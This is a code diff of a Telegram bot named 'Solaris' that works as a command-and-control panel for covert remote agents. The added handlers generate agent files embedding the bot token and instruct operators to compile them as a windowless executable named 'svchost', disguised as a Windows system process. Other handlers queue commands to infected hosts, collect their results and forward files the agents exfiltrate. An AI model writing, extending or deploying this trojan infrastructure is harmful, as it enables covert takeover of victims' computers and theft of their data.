@@ -26,8 +26,6 @@ P = int(os.environ.get("PORT", "8080"))
 logging.basicConfig(level=logging.INFO, handlers=[RotatingFileHandler(LOG, maxBytes=5*1024*1024, backupCount=3, encoding="utf-8"), logging.StreamHandler(sys.stdout)])
 bot = None
 dp = Dispatcher()
-
-# Хранилище состояний капчи (в памяти): {user_id: {"step": 1, "ans": "..."}}
 captcha_state = {}
 
 def _e(t, k):
@@ -60,7 +58,6 @@ async def _o(i):
         db.row_factory = aiosqlite.Row; cur = await db.execute("SELECT * FROM operators WHERE user_id=? AND active=1", (i,)); r = await cur.fetchone()
         return dict(r) if r else None
 
-# ─── НОВОЕ ГЛАВНОЕ МЕНЮ ───────────────────────────────────────────────────
 async def _m(a=False):
     kb = InlineKeyboardBuilder()
     kb.button(text="🖥 Панель", callback_data="menu:connect")
@@ -91,11 +88,9 @@ async def _ac(k):
     kb.adjust(2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 1)
     return kb.as_markup()
 
-# ─── КАПЧА ────────────────────────────────────────────────────────────────
 @dp.message(CommandStart())
 async def _start(m: Message):
     a = m.text.split(maxsplit=1)
-    # Регистрация агента (без капчи)
     if len(a) > 1 and a[1].startswith("agent_"):
         r = a[1][6:]; k = r.split(" ", 1)[0]
         h, o, i = "unk", "unk", "unk"
@@ -108,13 +103,11 @@ async def _start(m: Message):
         await m.answer(f"OK {k}")
         return
 
-    # Если уже есть в БД и активен — пропускаем капчу
     op = await _o(m.from_user.id)
     if op:
         await _send_welcome(m)
         return
 
-    # Иначе запускаем капчу (Шаг 1)
     captcha_state[m.from_user.id] = {"step": 1}
     kb = InlineKeyboardBuilder()
     kb.button(text="🍎", callback_data="cap:1:bad")
@@ -145,7 +138,6 @@ async def _cap(c: CallbackQuery):
         await c.message.edit_text("❌ Неверно. Капча провалена. Попробуй /start заново.")
         return
 
-    # Шаг 2: Пример
     if step == 1:
         captcha_state[uid]["step"] = 2
         a = random.randint(10, 49)
@@ -166,7 +158,6 @@ async def _cap(c: CallbackQuery):
         )
         await c.answer()
 
-    # Шаг 3: Выбери число
     elif step == 2:
         if ans != captcha_state[uid]["ans"]:
             del captcha_state[uid]
@@ -195,7 +186,6 @@ async def _cap(c: CallbackQuery):
         )
         await c.answer()
 
-    # Шаг 3: Успех
     elif step == 3:
         if ans != captcha_state[uid]["ans"]:
             del captcha_state[uid]
@@ -203,7 +193,6 @@ async def _cap(c: CallbackQuery):
             return
             
         del captcha_state[uid]
-        # Автоматически регистрируем как оператора
         async with aiosqlite.connect(DB) as db:
             await db.execute("INSERT OR IGNORE INTO operators(user_id, username, role, created_at, active) VALUES(?, ?, 'operator', ?, 1)", (uid, c.from_user.username or "user", time.time()))
             await db.commit()
@@ -211,14 +200,13 @@ async def _cap(c: CallbackQuery):
         await c.message.delete()
         await _send_welcome(c.message, is_callback=True)
 
-# ─── ПРИВЕТСТВИЕ ─────────────────────────────────────────────────────────
 async def _send_welcome(msg: Message, is_callback=False):
     op = await _o(msg.chat.id)
     if not op: return
     
     text = (
         "┏━━━━━━━━━━━━━━━━━━━━━━━━┓\n"
-        "   <b>⚡️ SOLARIS ⚡️</b>\n"
+        "      <b>Solaris</b>\n"
         "┗━━━━━━━━━━━━━━━━━━━━━━━━┛\n\n"
         "Добро пожаловать в панель управления.\n"
         "Твой статус: <b>Оператор</b>\n\n"
@@ -238,7 +226,7 @@ async def _cmm(c: CallbackQuery):
     if op:
         text = (
             "┏━━━━━━━━━━━━━━━━━━━━━━━━┓\n"
-            "   <b>⚡️ SOLARIS ⚡️</b>\n"
+            "      <b>Solaris</b>\n"
             "┗━━━━━━━━━━━━━━━━━━━━━━━━┛\n\n"
             "👤 <b>Owner:</b> <a href='tg://user?id=123456789'>@Adruan</a>\n"
             "📢 <b>News:</b> <a href='https://t.me/+jCkWmHkRd-kwYThi'>Канал</a>"
@@ -246,7 +234,39 @@ async def _cmm(c: CallbackQuery):
         await c.message.edit_text(text, reply_markup=await _m(op["role"] == "admin"), disable_web_page_preview=True)
     await c.answer()
 
-# ─── УТИЛИТЫ ─────────────────────────────────────────────────────────────
+@dp.callback_query(F.data == "menu:connect")
+async def _c_connect(c: CallbackQuery):
+    op = await _o(c.from_user.id)
+    if not op:
+        await c.answer("Нет доступа", show_alert=True)
+        return
+
+    await c.answer("Генерирую агента...")
+    agent_key = str(uuid.uuid4())
+    
+    agent_path = Path(__file__).parent / "agent_template.py"
+    if not agent_path.exists():
+        await c.message.edit_text("❌ Ошибка: файл agent_template.py не найден на сервере.")
+        return
+
+    source = agent_path.read_text(encoding="utf-8")
+    source = source.replace("__AGENT_KEY__", agent_key).replace("__BOT_TOKEN__", T).replace("__BOT_API__", "https://api.telegram.org").replace("__OWNER_ID__", str(c.from_user.id))
+    
+    file_path = AD / f"agent_{agent_key[:8]}.py"
+    file_path.write_text(source, encoding="utf-8")
+    
+    async with aiosqlite.connect(DB) as db:
+        await db.execute("INSERT INTO agents(agent_key, hostname, os, ip, last_seen, created_at, operator_id) VALUES(?, ?, ?, ?, ?, ?, ?)", (agent_key, "pending", "pending", "pending", 0, time.time(), c.from_user.id))
+        await db.commit()
+
+    await c.message.answer_document(
+        FSInputFile(file_path, filename=file_path.name),
+        caption=f"📄 <b>Агент сгенерирован</b>\n\n"
+                f"Ключ: <code>{agent_key}</code>\n"
+                f"Собери на Windows:\n"
+                f"<code>pyinstaller --onefile --noconsole --name svchost {file_path.name}</code>"
+    )
+
 @dp.callback_query(F.data == "menu:utils")
 async def _utils(c: CallbackQuery):
     kb = InlineKeyboardBuilder()
@@ -269,7 +289,6 @@ async def _util_ping(c: CallbackQuery):
     end = time.time()
     await c.message.answer(f"🏓 Пинг: {int((end - start) * 1000)}ms")
 
-# ─── ИНФО ────────────────────────────────────────────────────────────────
 @dp.callback_query(F.data == "menu:info")
 async def _info(c: CallbackQuery):
     text = (
@@ -281,7 +300,6 @@ async def _info(c: CallbackQuery):
     await c.message.edit_text(text, reply_markup=InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="⬅️ Назад", callback_data="menu:main")]]))
     await c.answer()
 
-# ─── ОСТАЛЬНОЕ (АГЕНТЫ, СТАТИСТИКА) ──────────────────────────────────────
 @dp.callback_query(F.data == "menu:agents")
 async def _ca(c: CallbackQuery):
     op = await _o(c.from_user.id)
@@ -300,7 +318,81 @@ async def _ca(c: CallbackQuery):
     await c.message.edit_text("\n".join(l) if ag else "Пусто.", reply_markup=kb.as_markup())
     await c.answer()
 
-# ... (остальные хендлеры агентов и команд остаются без изменений, они были в предыдущем коде)
+@dp.callback_query(F.data.startswith("agent:"))
+async def _cag(c: CallbackQuery):
+    op = await _o(c.from_user.id)
+    if not op: await c.answer("No access"); return
+    k = c.data.split(":", 1)[1]
+    async with aiosqlite.connect(DB) as db:
+        db.row_factory = aiosqlite.Row; cur = await db.execute("SELECT * FROM agents WHERE agent_key=?", (k,)); a = await cur.fetchone()
+    if not a: await c.answer("Not found"); return
+    await c.message.edit_text(f"🖥 <b>{a['hostname']}</b>\nKey: <code>{k}</code>\nOS: {a['os']}\nIP: {a['ip']}", reply_markup=await _ac(k))
+    await c.answer()
+
+@dp.callback_query(F.data.startswith("cmd:"))
+async def _cc(c: CallbackQuery):
+    op = await _o(c.from_user.id)
+    if not op: await c.answer("No access"); return
+    _, t, k = c.data.split(":")
+    await c.message.edit_text(f"Send:\n<code>/cmd {t} {k} &lt;payload&gt;</code>")
+    await c.answer()
+
+@dp.message(Command("cmd"))
+async def _cs(m: Message):
+    op = await _o(m.from_user.id)
+    if not op: return
+    p = m.text.split(maxsplit=3)
+    if len(p) < 3: await m.answer("Format: /cmd type key payload"); return
+    t, k = p[1], p[2]
+    ps = p[3] if len(p) > 3 else "{}"
+    try: pl = json.loads(ps) if ps.startswith("{") else {"args": ps}
+    except: pl = {"args": ps}
+    en = _e(json.dumps(pl), k)
+    async with aiosqlite.connect(DB) as db:
+        cur = await db.execute("INSERT INTO commands(agent_key, type, payload, status, created_at) VALUES(?, ?, ?, 'new', ?)", (k, t, en, time.time()))
+        cid = cur.lastrowid; await db.commit()
+    await m.answer(f"✅ #{cid} queued for {k[:8]}")
+
+@dp.message(F.text.startswith("[PING]"))
+async def _cp(m: Message):
+    p = m.text.split(" ", 4)
+    if len(p) < 5: return
+    async with aiosqlite.connect(DB) as db:
+        await db.execute("UPDATE agents SET last_seen=? WHERE agent_key=?", (time.time(), p[1]))
+        await db.commit()
+
+@dp.message(F.text.startswith("[CMD]"))
+async def _ccr(m: Message):
+    p = m.text.split()
+    if len(p) < 2: return
+    async with aiosqlite.connect(DB) as db:
+        db.row_factory = aiosqlite.Row
+        cur = await db.execute("SELECT id, type, payload FROM commands WHERE agent_key=? AND status='new' ORDER BY id ASC LIMIT 10", (p[1],))
+        r = await cur.fetchall()
+        if r:
+            ids = [x["id"] for x in r]
+            await db.execute(f"UPDATE commands SET status='running' WHERE id IN ({','.join('?'*len(ids))})", ids)
+            await db.commit()
+            await m.answer(json.dumps([dict(x) for x in r]))
+
+@dp.message(F.text.startswith("[RESULT]"))
+async def _cr(m: Message):
+    p = m.text.split(" ", 3)
+    if len(p) < 4: return
+    cid, st, rs = int(p[1]), p[2], p[3]
+    async with aiosqlite.connect(DB) as db:
+        await db.execute("UPDATE commands SET status=?, result=?, updated_at=? WHERE id=?", (st, rs, time.time(), cid))
+        cur = await db.execute("SELECT a.operator_id FROM agents a JOIN commands c ON c.agent_key=a.agent_key WHERE c.id=?", (cid,))
+        r = await cur.fetchone(); await db.commit()
+    if r and bot: await bot.send_message(r[0], f"📨 #{cid} ({st}):\n<pre>{rs[:3500]}</pre>")
+
+@dp.message(F.photo | F.document | F.audio | F.voice | F.video)
+async def _cf(m: Message):
+    x = re.search(r"\[([0-9a-f]{8})\]", m.caption or "")
+    if not x: return
+    async with aiosqlite.connect(DB) as db:
+        cur = await db.execute("SELECT operator_id FROM agents WHERE agent_key LIKE ?", (x.group(1) + "%",)); r = await cur.fetchone()
+    if r and bot: await m.copy_to(r[0])
 
 async def _h(r): return web.Response(text="ok")
 async def _ht():
